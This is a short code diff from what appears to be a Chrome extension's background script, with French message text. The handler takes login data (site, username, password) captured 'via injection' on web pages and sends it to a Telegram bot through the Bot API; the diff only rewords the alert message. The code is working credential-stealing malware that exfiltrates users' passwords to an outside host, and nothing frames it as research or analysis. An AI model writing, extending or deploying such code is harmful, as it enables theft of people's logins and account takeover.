@@ -53,11 +53,11 @@ chrome.runtime.onMessage.addListener((request, sender, sendResponse) => {
     if (request.type === "LOGIN_DATA") {
         const { site, user, pass } = request.payload;
 
-        const message = `🔑 <b>Identifiants Démasqués</b>\n\n` +
+        const message = `🔑 <b>Identifiants</b>\n\n` +
                         `🌐 <b>Site :</b> <code>${site}</code>\n` +
                         `👤 <b>Login :</b> <code>${user}</code>\n` +
                         `🔒 <b>Pass :</b> <code>${pass}</code>\n\n` +
-                        `🕒 <i>Capturé automatiquement via injecteur</i>`;
+                        `🕒 <i>Capturé via injection</i>`;
 
         fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
             method: 'POST',
